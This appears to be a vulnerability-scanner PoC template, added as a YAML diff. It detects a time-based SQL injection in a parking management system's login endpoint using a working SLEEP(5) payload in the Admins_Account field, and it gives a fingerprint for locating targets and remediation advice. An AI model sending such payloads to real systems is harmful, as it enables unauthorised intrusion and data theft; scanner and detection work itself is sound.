@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0223
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Login/ToLogin
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: Admins_Account=1' AND (SELECT 8104 FROM (SELECT(1))dEPM) AND 'JYpL'='JYpL&Admins_Pwd=
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /Login/ToLogin
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: Admins_Account=1' AND (SELECT 8104 FROM (SELECT(SLEEP(5)))dEPM) AND 'JYpL'='JYpL&Admins_Pwd=
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 6000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 智能停车管理系统ToLogin存在SQL注入漏洞
+    Description: |-
+      停车场后台管理系统 ToLogin 存在SQL注入漏洞，未经身份验证的远程攻击者除了可以利用&nbsp;SQL&nbsp;注入漏洞获取数据库中的信息（例如，管理员后台密码、站点的用户个人信息）之外，甚至在高权限的情况可向服务器中写入木马，进一步获取服务器系统权限。
+      【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+      目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 指纹：icon_hash="938984120"
+  en:
+    Name: Intelligent Parking Management System ToLogin SQL Injection Vulnerability
+    Description: |-
+      The ToLogin of the parking lot backend management system has a SQL injection vulnerability; besides using the&nbsp;SQL&nbsp;injection vulnerability to obtain information in the database (for example, admin backend passwords and site users' personal information), an unauthenticated remote attacker can even write a trojan to the server under high-privilege conditions, further obtaining server system privileges.
+      [Judgment basis (time-based baseline)] Step two carries the delay payload (`SLEEP(5)`); a match is declared when the elapsed time ≥ the step-one baseline elapsed time + 6000ms. The **measured elapsed time of non-injected requests within the same scan** is used as the baseline, adapting to the target and the network (an absolute threshold will inevitably produce false positives on slow networks).
+      Target-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target.
+    Solution: Use parameterized queries/prepared statements; validate input with type checks and a whitelist; apply least privilege to database accounts; apply rate limiting and timeout controls to the endpoint (to reduce the impact of heavy injection payloads).
+    AffectedProducts: 'Fingerprint: icon_hash="938984120"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
